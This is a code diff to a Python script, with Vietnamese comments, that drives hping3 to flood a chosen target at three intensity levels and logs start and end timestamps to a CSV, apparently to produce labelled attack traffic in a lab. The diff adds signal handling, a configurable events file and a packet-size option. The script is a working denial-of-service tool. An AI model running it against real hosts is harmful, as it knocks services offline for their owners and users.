@@ -3,12 +3,22 @@ import time
 import csv
 import os
 import shutil
+import signal
 
 # ms giua cac goi, cang nho cang manh. 'high' dung che do --flood cua hping3.
 LEVELS = {'low': 100, 'medium': 20, 'high': 2}
 
 
-def run_flood(target, level, duration, size=64, events_csv='events.csv'):
+def _raise_exit(signum, frame):
+    # SIGTERM/SIGINT -> SystemExit de khoi finally chay: dung hping3 va
+    # van ghi flood_end (truoc day bi kill thi mat moc flood_end).
+    raise SystemExit(128 + signum)
+
+
+def run_flood(target, level, duration, size=64, events_csv=None):
+    if events_csv is None:
+        events_csv = os.getenv('FLOOD_EVENTS_CSV', 'events.csv')
+
     if level not in LEVELS:
         raise ValueError(f"level khong hop le: {level}")
 
@@ -30,8 +40,8 @@ def run_flood(target, level, duration, size=64, events_csv='events.csv'):
 
     cmd.append(target)
 
-    start_ts = time.time()
-    log_event(events_csv, 'flood_start', target, level, start_ts)
+    signal.signal(signal.SIGTERM, _raise_exit)
+    signal.signal(signal.SIGINT, _raise_exit)
 
     # Bo stdout/stderr cua hping3 de khong lam day terminal.
     proc = subprocess.Popen(
@@ -39,6 +49,9 @@ def run_flood(target, level, duration, size=64, events_csv='events.csv'):
         stdout=subprocess.DEVNULL,
         stderr=subprocess.DEVNULL
     )
+
+    start_ts = time.time()
+    log_event(events_csv, 'flood_start', target, level, start_ts)
 
     try:
         time.sleep(duration)
@@ -50,8 +63,9 @@ def run_flood(target, level, duration, size=64, events_csv='events.csv'):
             proc.kill()
             proc.wait()
 
-    end_ts = time.time()
-    log_event(events_csv, 'flood_end', target, level, end_ts)
+        # Trong finally: ghi flood_end ca khi bi dung som (SIGTERM).
+        end_ts = time.time()
+        log_event(events_csv, 'flood_end', target, level, end_ts)
 
 
 def log_event(path, event_type, target, level, ts):
@@ -70,7 +84,9 @@ if __name__ == '__main__':
     import sys
 
     if len(sys.argv) < 4:
-        print("Dung: sudo python3 flood.py <target> <low|medium|high> <duration_giay>")
+        print("Dung: sudo python3 flood.py <target> <low|medium|high> <duration_giay> [size_byte]")
+        print("File su kien: bien moi truong FLOOD_EVENTS_CSV (mac dinh ./events.csv)")
         sys.exit(1)
 
-    run_flood(sys.argv[1], sys.argv[2], float(sys.argv[3]))
+    size = int(sys.argv[4]) if len(sys.argv) > 4 else 64
+    run_flood(sys.argv[1], sys.argv[2], float(sys.argv[3]), size=size)
